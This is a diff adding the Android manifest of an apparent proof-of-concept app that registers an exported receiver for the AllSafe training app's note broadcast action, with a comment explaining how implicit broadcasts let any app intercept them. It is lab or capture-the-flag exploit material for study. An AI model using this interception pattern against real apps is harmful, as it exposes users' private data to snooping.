@@ -1,0 +1,66 @@
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="com.poc.noteintercept"
+    android:versionCode="1"
+    android:versionName="1.0" >
+
+    <uses-sdk
+        android:minSdkVersion="24"
+        android:targetSdkVersion="29" />
+
+    <uses-permission android:name="android.permission.INTERNET" />
+
+    <permission
+        android:name="com.poc.noteintercept.DYNAMIC_RECEIVER_NOT_EXPORTED_PERMISSION"
+        android:protectionLevel="signature" />
+
+    <uses-permission android:name="com.poc.noteintercept.DYNAMIC_RECEIVER_NOT_EXPORTED_PERMISSION" />
+
+    <application
+        android:allowBackup="false"
+        android:appComponentFactory="androidx.core.app.CoreComponentFactory"
+        android:debuggable="true"
+        android:extractNativeLibs="false"
+        android:icon="@android:mipmap/sym_def_app_icon"
+        android:label="Note Intercept PoC"
+        android:theme="@android:style/Theme.Material.Light" >
+        <activity
+            android:name="com.poc.noteintercept.MainActivity"
+            android:exported="true" >
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <!--
+          This receiver deliberately mirrors the action string AllSafe's
+          InsecureBroadcastReceiver challenge broadcasts to. Because AllSafe
+          resolves targets via queryBroadcastReceivers() on an implicit
+          intent instead of addressing itself explicitly (setPackage) or
+          guarding with a signature permission, ANY app declaring this
+          action in its manifest - like this one - gets the broadcast.
+        -->
+        <receiver
+            android:name="com.poc.noteintercept.NoteInterceptReceiver"
+            android:exported="true" >
+            <intent-filter>
+                <action android:name="infosecadventures.allsafe.action.PROCESS_NOTE" />
+            </intent-filter>
+        </receiver>
+
+        <provider
+            android:name="androidx.startup.InitializationProvider"
+            android:authorities="com.poc.noteintercept.androidx-startup"
+            android:exported="false" >
+            <meta-data
+                android:name="androidx.emoji2.text.EmojiCompatInitializer"
+                android:value="androidx.startup" />
+            <meta-data
+                android:name="androidx.lifecycle.ProcessLifecycleInitializer"
+                android:value="androidx.startup" />
+        </provider>
+    </application>
+
+</manifest>
